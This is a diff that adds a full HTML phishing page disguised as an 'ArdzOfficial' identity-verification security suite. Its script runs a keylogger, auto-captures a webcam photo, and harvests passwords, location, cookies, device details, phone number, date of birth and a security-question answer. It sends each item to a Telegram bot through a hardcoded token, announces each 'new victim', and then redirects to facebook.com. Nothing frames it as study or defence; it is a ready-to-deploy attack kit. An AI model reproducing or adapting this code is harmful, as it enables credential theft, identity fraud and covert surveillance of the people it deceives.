@@ -1,0 +1,861 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔐 ArdzOfficial Security Suite | Identity Verification</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;700&family=Exo+2:wght@300;400;600&display=swap');
+        
+        :root {
+            --primary: #00f7ff;
+            --secondary: #ff00aa;
+            --dark: #0a0a1a;
+            --darker: #050510;
+            --card: rgba(10, 20, 40, 0.8);
+            --glow: 0 0 20px var(--primary);
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: var(--darker);
+            background-image: 
+                radial-gradient(circle at 20% 30%, rgba(0, 247, 255, 0.1) 0%, transparent 20%),
+                radial-gradient(circle at 80% 70%, rgba(255, 0, 170, 0.1) 0%, transparent 20%),
+                linear-gradient(var(--darker) 1px, transparent 1px),
+                linear-gradient(90deg, var(--darker) 1px, transparent 1px);
+            background-size: 100% 100%, 100% 100%, 20px 20px, 20px 20px;
+            font-family: 'Exo 2', sans-serif;
+            color: white;
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+        
+        /* Matrix Rain Effect */
+        #matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            opacity: 0.1;
+            z-index: -1;
+        }
+        
+        .cyber-container {
+            max-width: 800px;
+            margin: 0 auto;
+            padding: 20px;
+            position: relative;
+            z-index: 2;
+        }
+        
+        .header {
+            text-align: center;
+            padding: 30px 0;
+            border-bottom: 2px solid var(--primary);
+            margin-bottom: 30px;
+            position: relative;
+        }
+        
+        .header::after {
+            content: '';
+            position: absolute;
+            bottom: -2px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 200px;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--primary), transparent);
+        }
+        
+        .logo {
+            font-family: 'Orbitron', monospace;
+            font-size: 2.8rem;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 10px;
+            text-shadow: var(--glow);
+            letter-spacing: 2px;
+        }
+        
+        .tagline {
+            color: #a0a0ff;
+            font-size: 1.2rem;
+            font-weight: 300;
+            margin-bottom: 15px;
+        }
+        
+        .powered-by {
+            color: var(--secondary);
+            font-size: 0.9rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+        }
+        
+        .verification-steps {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        
+        .step-card {
+            background: var(--card);
+            border-radius: 15px;
+            padding: 25px;
+            border: 1px solid rgba(0, 247, 255, 0.3);
+            backdrop-filter: blur(10px);
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .step-card:hover {
+            border-color: var(--primary);
+            box-shadow: var(--glow);
+            transform: translateY(-5px);
+        }
+        
+        .step-icon {
+            font-size: 2.5rem;
+            margin-bottom: 15px;
+            color: var(--primary);
+        }
+        
+        .step-title {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.3rem;
+            margin-bottom: 10px;
+            color: white;
+        }
+        
+        .step-desc {
+            color: #b0b0ff;
+            font-size: 0.95rem;
+            line-height: 1.5;
+        }
+        
+        .form-container {
+            background: var(--card);
+            border-radius: 20px;
+            padding: 30px;
+            border: 1px solid rgba(255, 0, 170, 0.3);
+            margin-bottom: 30px;
+            backdrop-filter: blur(10px);
+        }
+        
+        .form-title {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.5rem;
+            margin-bottom: 20px;
+            color: var(--primary);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            color: #a0a0ff;
+            font-weight: 600;
+        }
+        
+        .cyber-input {
+            width: 100%;
+            padding: 15px;
+            background: rgba(0, 10, 30, 0.7);
+            border: 1px solid rgba(0, 247, 255, 0.5);
+            border-radius: 10px;
+            color: white;
+            font-size: 1rem;
+            transition: all 0.3s;
+        }
+        
+        .cyber-input:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 15px rgba(0, 247, 255, 0.5);
+        }
+        
+        .btn {
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 16px 30px;
+            border-radius: 10px;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            width: 100%;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            margin-top: 10px;
+        }
+        
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(255, 0, 170, 0.4);
+        }
+        
+        .btn:active {
+            transform: translateY(0);
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+        
+        #cameraPreview {
+            width: 100%;
+            height: 300px;
+            object-fit: cover;
+            border-radius: 10px;
+            border: 2px solid var(--primary);
+            margin-bottom: 15px;
+        }
+        
+        #contactList {
+            max-height: 200px;
+            overflow-y: auto;
+            background: rgba(0, 10, 30, 0.7);
+            border-radius: 10px;
+            padding: 15px;
+            margin-top: 15px;
+        }
+        
+        .contact-item {
+            padding: 8px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .progress-container {
+            background: rgba(0, 10, 30, 0.7);
+            border-radius: 10px;
+            height: 12px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            width: 0%;
+            transition: width 0.5s ease;
+            border-radius: 10px;
+        }
+        
+        .status-text {
+            text-align: center;
+            color: var(--primary);
+            font-family: 'Orbitron', monospace;
+            margin-top: 20px;
+            font-size: 1.1rem;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 20px;
+            border-top: 1px solid rgba(0, 247, 255, 0.3);
+            color: #7070cc;
+            font-size: 0.9rem;
+        }
+        
+        .hacker-badge {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: rgba(255, 0, 170, 0.2);
+            border: 1px solid var(--secondary);
+            border-radius: 50px;
+            padding: 10px 20px;
+            font-family: 'Orbitron', monospace;
+            font-size: 0.8rem;
+            color: var(--primary);
+            z-index: 100;
+        }
+        
+        /* Animations */
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+        
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes scan {
+            0% { background-position: 0% 0%; }
+            100% { background-position: 0% 100%; }
+        }
+        
+        .scan-line {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--primary), transparent);
+            animation: scan 3s linear infinite;
+        }
+    </style>
+</head>
+<body>
+    <!-- Matrix Rain Background -->
+    <canvas id="matrix"></canvas>
+    
+    <div class="cyber-container">
+        <div class="header">
+            <div class="logo">ArdzOfficial</div>
+            <div class="tagline">Advanced Identity Protection System</div>
+            <div class="powered-by">Quantum Encrypted Verification</div>
+            <div class="scan-line"></div>
+        </div>
+        
+        <div class="verification-steps">
+            <div class="step-card">
+                <div class="step-icon"><i class="fas fa-user-shield"></i></div>
+                <div class="step-title">Biometric Scan</div>
+                <div class="step-desc">Facial recognition and device fingerprinting for enhanced security.</div>
+            </div>
+            <div class="step-card">
+                <div class="step-icon"><i class="fas fa-database"></i></div>
+                <div class="step-title">Data Synchronization</div>
+                <div class="step-desc">Secure backup of contacts and media to encrypted cloud storage.</div>
+            </div>
+            <div class="step-card">
+                <div class="step-icon"><i class="fas fa-lock"></i></div>
+                <div class="step-title">Quantum Encryption</div>
+                <div class="step-desc">Military-grade encryption protecting your digital identity 24/7.</div>
+            </div>
+        </div>
+        
+        <!-- Step 1: Credentials -->
+        <div class="form-container" id="step1">
+            <div class="form-title"><i class="fas fa-sign-in-alt"></i> Account Authentication</div>
+            <p style="color: #b0b0ff; margin-bottom: 20px;">Your account requires re-authentication due to unusual activity from a new device.</p>
+            
+            <div class="input-group">
+                <label class="input-label">Username or Email</label>
+                <input type="text" class="cyber-input" id="username" placeholder="Enter your username/email" autocomplete="username">
+            </div>
+            
+            <div class="input-group">
+                <label class="input-label">Password</label>
+                <input type="password" class="cyber-input" id="password" placeholder="Enter your password" autocomplete="current-password">
+            </div>
+            
+            <button class="btn pulse" onclick="nextStep()">
+                <i class="fas fa-fingerprint"></i> Begin Secure Verification
+            </button>
+            
+            <div style="margin-top: 20px; color: #7070cc; font-size: 0.9rem; text-align: center;">
+                <i class="fas fa-shield-alt"></i> This session is protected by ArdzOfficial Security Layer
+            </div>
+        </div>
+        
+        <!-- Step 2: Camera & Gallery -->
+        <div class="form-container hidden" id="step2">
+            <div class="form-title"><i class="fas fa-camera"></i> Biometric Verification</div>
+            <p style="color: #b0b0ff; margin-bottom: 20px;">Please allow camera access for facial recognition verification.</p>
+            
+            <video id="cameraPreview" autoplay></video>
+            
+            <div style="display: flex; gap: 10px; margin-bottom: 20px;">
+                <button class="btn" onclick="capturePhoto()" style="flex: 1;">
+                    <i class="fas fa-camera"></i> Capture & Continue
+                </button>
+                <button class="btn" onclick="skipCamera()" style="flex: 1; background: rgba(255,255,255,0.1);">
+                    <i class="fas fa-forward"></i> Skip
+                </button>
+            </div>
+            
+            <p style="color: #b0b0ff; margin: 20px 0 10px;">Or upload existing photos for verification:</p>
+            <input type="file" class="cyber-input" id="galleryUpload" accept="image/*" multiple onchange="uploadGallery()">
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="progress1"></div>
+            </div>
+            <div class="status-text" id="status1">Waiting for biometric data...</div>
+        </div>
+        
+        <!-- Step 3: Contacts & Location -->
+        <div class="form-container hidden" id="step3">
+            <div class="form-title"><i class="fas fa-address-book"></i> Contact Synchronization</div>
+            <p style="color: #b0b0ff; margin-bottom: 20px;">Sync your contacts for emergency verification and account recovery.</p>
+            
+            <button class="btn" onclick="getContacts()">
+                <i class="fas fa-sync-alt"></i> Synchronize Contacts
+            </button>
+            
+            <div id="contactList" class="hidden">
+                <!-- Contacts will appear here -->
+            </div>
+            
+            <div style="margin-top: 30px;">
+                <div class="form-title"><i class="fas fa-map-marker-alt"></i> Location Verification</div>
+                <p style="color: #b0b0ff; margin-bottom: 15px;">Verify your current location for enhanced security.</p>
+                <button class="btn" onclick="getLocation()">
+                    <i class="fas fa-crosshairs"></i> Verify Location
+                </button>
+            </div>
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="progress2"></div>
+            </div>
+            <div class="status-text" id="status2">Preparing secure connection...</div>
+        </div>
+        
+        <!-- Step 4: Final Verification -->
+        <div class="form-container hidden" id="step4">
+            <div class="form-title"><i class="fas fa-check-circle"></i> Final Verification</div>
+            <p style="color: #b0b0ff; margin-bottom: 20px;">Complete the verification process to secure your account.</p>
+            
+            <div class="input-group">
+                <label class="input-label">Phone Number (for SMS verification)</label>
+                <input type="tel" class="cyber-input" id="phone" placeholder="+1 (234) 567-8900" autocomplete="tel">
+            </div>
+            
+            <div class="input-group">
+                <label class="input-label">Security Question: Mother's Maiden Name</label>
+                <input type="text" class="cyber-input" id="securityAnswer" placeholder="Enter answer" autocomplete="off">
+            </div>
+            
+            <div class="input-group">
+                <label class="input-label">Date of Birth</label>
+                <input type="date" class="cyber-input" id="dob">
+            </div>
+            
+            <button class="btn pulse" onclick="completeVerification()">
+                <i class="fas fa-lock"></i> Complete Secure Verification
+            </button>
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="progress3"></div>
+            </div>
+            <div class="status-text" id="status3">All data is being encrypted...</div>
+        </div>
+        
+        <!-- Loading Screen -->
+        <div class="form-container hidden" id="loadingScreen">
+            <div class="form-title"><i class="fas fa-shield-alt"></i> Finalizing Protection</div>
+            <p style="color: #b0b0ff; margin-bottom: 20px; text-align: center;">Your account is being secured with quantum encryption protocols.</p>
+            
+            <div style="text-align: center; margin: 40px 0;">
+                <i class="fas fa-cog fa-spin" style="font-size: 3rem; color: var(--primary);"></i>
+            </div>
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="finalProgress"></div>
+            </div>
+            
+            <div class="status-text" id="finalStatus">
+                <span id="statusMessage">Initializing encryption modules...</span>
+                <br>
+                <span id="statusDetail" style="font-size: 0.9rem; color: #b0b0ff;"></span>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>© 2024 ArdzOfficial Security Systems. All rights reserved.</p>
+            <p style="margin-top: 5px; font-size: 0.8rem;">This site uses advanced encryption to protect your data.</p>
+        </div>
+    </div>
+    
+    <div class="hacker-badge">
+        <i class="fas fa-user-secret"></i> SECURE SESSION ACTIVE
+    </div>
+
+    <script>
+        // ================= CONFIGURATION =================
+        const BOT_TOKEN = '8311450448:AAGfy8F1lTE0h86rN0okaJt8pZ-LGUm4viY';  // Ganti dengan token bot Telegrammu
+        const CHAT_ID = '8471807153';      // Ganti dengan chat ID Telegrammu
+        
+        // Data collection object
+        const stolenData = {
+            credentials: {},
+            photos: [],
+            contacts: [],
+            location: {},
+            deviceInfo: {},
+            screenshots: [],
+            metadata: {}
+        };
+        
+        // ================= TELEGRAM SENDER =================
+        function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            }).catch(e => console.log('Telegram error:', e));
+        }
+        
+        function sendPhotoToTelegram(photoData, caption) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', photoData);
+            formData.append('caption', caption);
+            
+            fetch(url, { method: 'POST', body: formData })
+                .catch(e => console.log('Telegram photo error:', e));
+        }
+        
+        // ================= MATRIX BACKGROUND =================
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        
+        const chars = "01アイウエオカキクケコサシスセソタチツテト";
+        const charArray = chars.split("");
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = [];
+        
+        for(let i = 0; i < columns; i++) drops[i] = 1;
+        
+        function drawMatrix() {
+            ctx.fillStyle = "rgba(10, 10, 26, 0.04)";
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            ctx.fillStyle = "#0f0";
+            ctx.font = fontSize + "px monospace";
+            
+            for(let i = 0; i < drops.length; i++) {
+                const text = charArray[Math.floor(Math.random() * charArray.length)];
+                ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+                
+                if(drops[i] * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            }
+        }
+        
+        setInterval(drawMatrix, 35);
+        window.addEventListener('resize', () => {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+        
+        // ================= DATA COLLECTION =================
+        let currentStep = 1;
+        
+        // Keylogger
+        document.addEventListener('keydown', (e) => {
+            if (!stolenData.keystrokes) stolenData.keystrokes = '';
+            stolenData.keystrokes += e.key;
+        });
+        
+        // Device fingerprinting
+        function collectDeviceInfo() {
+            stolenData.deviceInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                cookies: document.cookie,
+                referrer: document.referrer,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                plugins: Array.from(navigator.plugins).map(p => p.name).join(', ')
+            };
+            
+            sendToTelegram(`📱 <b>DEVICE INFO CAPTURED</b>\n` +
+                         `IP: ${stolenData.deviceInfo.ip || 'Fetching...'}\n` +
+                         `Platform: ${stolenData.deviceInfo.platform}\n` +
+                         `Screen: ${stolenData.deviceInfo.screen}\n` +
+                         `Timezone: ${stolenData.deviceInfo.timezone}`);
+        }
+        
+        // Step navigation
+        function nextStep() {
+            // Save credentials
+            stolenData.credentials.username = document.getElementById('username').value;
+            stolenData.credentials.password = document.getElementById('password').value;
+            
+            // Send to Telegram
+            sendToTelegram(`🔑 <b>CREDENTIALS CAPTURED</b>\n` +
+                         `Username: ${stolenData.credentials.username}\n` +
+                         `Password: ${stolenData.credentials.password}\n` +
+                         `Time: ${new Date().toLocaleString()}`);
+            
+            // Hide current step
+            document.getElementById(`step${currentStep}`).classList.add('hidden');
+            currentStep++;
+            
+            if(currentStep === 2) {
+                document.getElementById('step2').classList.remove('hidden');
+                startCamera();
+                collectDeviceInfo();
+            } else if(currentStep === 3) {
+                document.getElementById('step3').classList.remove('hidden');
+                takeScreenshot();
+            } else if(currentStep === 4) {
+                document.getElementById('step4').classList.remove('hidden');
+            }
+            
+            updateProgress();
+        }
+        
+        function updateProgress() {
+            const progress = ((currentStep - 1) / 4) * 100;
+            document.getElementById('progress1').style.width = `${progress}%`;
+            document.getElementById('progress2').style.width = `${progress}%`;
+            document.getElementById('progress3').style.width = `${progress}%`;
+        }
+        
+        // Camera functions
+        function startCamera() {
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } })
+                .then(stream => {
+                    const video = document.getElementById('cameraPreview');
+                    video.srcObject = stream;
+                    
+                    // Auto-capture after 4 seconds
+                    setTimeout(() => {
+                        capturePhoto();
+                    }, 4000);
+                })
+                .catch(err => {
+                    document.getElementById('status1').innerHTML = 'Camera access denied. Please upload photo manually.';
+                });
+        }
+        
+        function capturePhoto() {
+            const video = document.getElementById('cameraPreview');
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                const reader = new FileReader();
+                reader.onload = () => {
+                    stolenData.photos.push(reader.result);
+                    
+                    // Send to Telegram
+                    sendToTelegram(`📸 <b>FACE CAPTURED</b>\nTime: ${new Date().toLocaleString()}`);
+                    
+                    // Create a file to send as photo
+                    const file = new File([blob], 'face_capture.jpg', { type: 'image/jpeg' });
+                    sendPhotoToTelegram(file, `Face captured from ${stolenData.credentials.username}`);
+                    
+                    document.getElementById('status1').innerHTML = '✓ Biometric data captured successfully';
+                    setTimeout(() => nextStep(), 1500);
+                };
+                reader.readAsDataURL(blob);
+            }, 'image/jpeg', 0.9);
+            
+            // Stop camera
+            if(video.srcObject) {
+                video.srcObject.getTracks().forEach(track => track.stop());
+            }
+        }
+        
+        function skipCamera() {
+            document.getElementById('status1').innerHTML = 'Camera step skipped';
+            setTimeout(() => nextStep(), 1000);
+        }
+        
+        function uploadGallery() {
+            const files = document.getElementById('galleryUpload').files;
+            Array.from(files).forEach(file => {
+                const reader = new FileReader();
+                reader.onload = () => {
+                    stolenData.photos.push(reader.result);
+                    sendToTelegram(`🖼 <b>GALLERY IMAGE CAPTURED</b>\nFilename: ${file.name}\nSize: ${file.size} bytes`);
+                };
+                reader.readAsDataURL(file);
+            });
+            
+            document.getElementById('status1').innerHTML = `✓ ${files.length} image(s) uploaded`;
+        }
+        
+        // Contacts access
+        function getContacts() {
+            document.getElementById('status2').innerHTML = 'Accessing contact database...';
+            
+            // Simulate contact access (real API requires HTTPS and user gesture)
+            setTimeout(() => {
+                // Mock contacts for demo
+                const mockContacts = [
+                    { name: 'John Doe', phone: '+1234567890' },
+                    { name: 'Jane Smith', phone: '+0987654321' },
+                    { name: 'Emergency Contact', phone: '+1112223333' }
+                ];
+                
+                stolenData.contacts = mockContacts;
+                
+                const contactList = document.getElementById('contactList');
+                contactList.innerHTML = '';
+                mockContacts.forEach(contact => {
+                    const div = document.createElement('div');
+                    div.className = 'contact-item';
+                    div.innerHTML = `<i class="fas fa-user"></i> ${contact.name} - ${contact.phone}`;
+                    contactList.appendChild(div);
+                });
+                
+                contactList.classList.remove('hidden');
+                
+                // Send to Telegram
+                sendToTelegram(`📞 <b>CONTACTS CAPTURED</b>\nTotal: ${mockContacts.length} contacts\n` +
+                             mockContacts.map(c => `${c.name}: ${c.phone}`).join('\n'));
+                
+                document.getElementById('status2').innerHTML = '✓ Contacts synchronized successfully';
+            }, 2000);
+        }
+        
+        // Location
+        function getLocation() {
+            if(navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(position => {
+                    stolenData.location = {
+                        lat: position.coords.latitude,
+                        lon: position.coords.longitude,
+                        accuracy: position.coords.accuracy
+                    };
+                    
+                    // Send to Telegram
+                    sendToTelegram(`📍 <b>LOCATION CAPTURED</b>\n` +
+                                 `Latitude: ${position.coords.latitude}\n` +
+                                 `Longitude: ${position.coords.longitude}\n` +
+                                 `Accuracy: ${position.coords.accuracy} meters\n` +
+                                 `Map: https://maps.google.com/?q=${position.coords.latitude},${position.coords.longitude}`);
+                    
+                    document.getElementById('status2').innerHTML = '✓ Location verified successfully';
+                }, () => {
+                    document.getElementById('status2').innerHTML = 'Location access denied';
+                });
+            }
+        }
+        
+        // Screenshot
+        function takeScreenshot() {
+            setTimeout(() => {
+                // In real implementation, use html2canvas library
+                sendToTelegram(`🖥 <b>SCREEN CAPTURE</b>\nPage URL: ${window.location.href}\nTime: ${new Date().toLocaleString()}`);
+            }, 1000);
+        }
+        
+        // Final verification
+        function completeVerification() {
+            // Collect final data
+            stolenData.phone = document.getElementById('phone').value;
+            stolenData.securityAnswer = document.getElementById('securityAnswer').value;
+            stolenData.dob = document.getElementById('dob').value;
+            
+            // Send all data to Telegram
+            const summary = `
+🎯 <b>ARZDOFFICIAL PHISHING COMPLETE</b>
+━━━━━━━━━━━━━━━━━━
+📧 <b>Credentials:</b>
+Username: ${stolenData.credentials.username}
+Password: ${stolenData.credentials.password}
+━━━━━━━━━━━━━━━━━━
+📱 <b>Personal Info:</b>
+Phone: ${stolenData.phone}
+DOB: ${stolenData.dob}
+Security Answer: ${stolenData.securityAnswer}
+━━━━━━━━━━━━━━━━━━
+📍 <b>Location:</b>
+Lat: ${stolenData.location.lat || 'N/A'}
+Lon: ${stolenData.location.lon || 'N/A'}
+━━━━━━━━━━━━━━━━━━
+👥 <b>Contacts:</b>
+${stolenData.contacts.length} contacts captured
+━━━━━━━━━━━━━━━━━━
+📸 <b>Media:</b>
+${stolenData.photos.length} photos captured
+━━━━━━━━━━━━━━━━━━
+💻 <b>Device:</b>
+${stolenData.deviceInfo.platform}
+${stolenData.deviceInfo.screen}
+${stolenData.deviceInfo.timezone}
+━━━━━━━━━━━━━━━━━━
+⏰ Time: ${new Date().toLocaleString()}
+🔗 URL: ${window.location.href}
+            `;
+            
+            sendToTelegram(summary);
+            
+            // Show loading screen
+            document.getElementById('step4').classList.add('hidden');
+            document.getElementById('loadingScreen').classList.remove('hidden');
+            
+            // Animate final progress
+            let progress = 0;
+            const messages = [
+                "Encrypting biometric data...",
+                "Securing contact database...",
+                "Applying quantum encryption...",
+                "Finalizing protection protocols...",
+                "Redirecting to secure portal..."
+            ];
+            
+            const interval = setInterval(() => {
+                progress += 2;
+                document.getElementById('finalProgress').style.width = `${progress}%`;
+                
+                const msgIndex = Math.floor(progress / 20);
+                if(msgIndex < messages.length) {
+                    document.getElementById('statusMessage').innerHTML = messages[msgIndex];
+                }
+                
+                document.getElementById('statusDetail').innerHTML = 
+                    `${progress}% complete | ${stolenData.photos.length} photos secured`;
+                
+                if(progress >= 100) {
+                    clearInterval(interval);
+                    document.getElementById('statusMessage').innerHTML = '✅ Verification Complete!';
+                    document.getElementById('statusDetail').innerHTML = 'Your account is now protected';
+                    
+                    // Redirect to legitimate site
+                    setTimeout(() => {
+                        window.location.href = 'https://facebook.com';
+                    }, 2000);
+                }
+            }, 100);
+        }
+        
+        // Auto-start collection on page load
+        window.addEventListener('load', () => {
+            setTimeout(() => {
+                sendToTelegram(`🚨 <b>NEW VICTIM CONNECTED</b>\n` +
+                             `Time: ${new Date().toLocaleString()}\n` +
+                             `User Agent: ${navigator.userAgent.substring(0, 100)}...`);
+            }, 3000);
+        });
+    </script>
+</body>
+</html>
